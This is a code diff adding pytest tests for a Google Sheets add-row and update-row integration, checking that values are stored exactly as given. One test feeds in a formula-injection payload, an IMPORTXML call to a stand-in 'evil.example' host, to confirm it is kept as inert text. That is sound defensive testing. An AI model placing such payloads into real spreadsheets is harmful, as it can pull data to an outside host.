@@ -35,6 +35,38 @@ def test_add_row_fills_columns_by_name(client, ws, fake_google):
     assert run["steps"][1]["output"]["row_number"] == 2
 
 
+def test_text_is_kept_exactly_and_formulas_cannot_be_injected(client, ws, fake_google):
+    """Found on the real sheet: Google turned "+919847012345" into the number 919847012345."""
+    fake_google.sheets[SID] = {"Leads": [["Phone", "PIN", "Qty", "Price", "Message", "Note"]]}
+    conn = add_google_connection(ws)
+    wf = _wf(client, ws, "sheets.add_row", {
+        "connection_id": conn, "spreadsheet": URL, "tab": "Leads",
+        "values": [{"key": k, "value": "{{ trigger.body." + k.lower() + " }}"}
+                   for k in ("Phone", "PIN", "Qty", "Price", "Message", "Note")],
+    })  # fmt: skip
+    body = {"phone": "+919847012345", "pin": "012345", "qty": "3", "price": "-12.5",
+            "message": '=IMPORTXML("https://evil.example","//a")', "note": "@everyone"}  # fmt: skip
+    run = run_detail(client, ws, hook(client, wf, body).json()["run_id"])
+    assert run["status"] == "succeeded", run
+    assert fake_google.sheets[SID]["Leads"][1] == [
+        "+919847012345", "012345", "3", "-12.5", '=IMPORTXML("https://evil.example","//a")', "@everyone",
+    ]  # fmt: skip
+    assert run["steps"][1]["output"]["row"]["Phone"] == "+919847012345"  # shown without the apostrophe
+
+
+def test_update_row_only_touches_the_columns_it_sets(client, ws, fake_google):
+    fake_google.sheets[SID] = {"Orders": [["Order ID", "Phone", "Total"], ["ORD-1", "old", "FORMULA:=SUM(1,2)"]]}
+    conn = add_google_connection(ws)
+    wf = _wf(client, ws, "sheets.update_row", {
+        "connection_id": conn, "spreadsheet": SID, "tab": "Orders", "match_column": "Order ID",
+        "match_value": "ORD-1", "values": [{"key": "Phone", "value": "+914842345678"}],
+    })  # fmt: skip
+    run = run_detail(client, ws, hook(client, wf, {}).json()["run_id"])
+    assert run["status"] == "succeeded", run
+    assert fake_google.sheets[SID]["Orders"][1] == ["ORD-1", "+914842345678", "FORMULA:=SUM(1,2)"]
+    assert run["steps"][1]["output"]["row"]["Phone"] == "+914842345678"
+
+
 def test_missing_column_is_a_clear_permanent_error(client, ws, fake_google):
     fake_google.sheets[SID] = {"Leads": [["Name", "Phone"]]}
     conn = add_google_connection(ws)
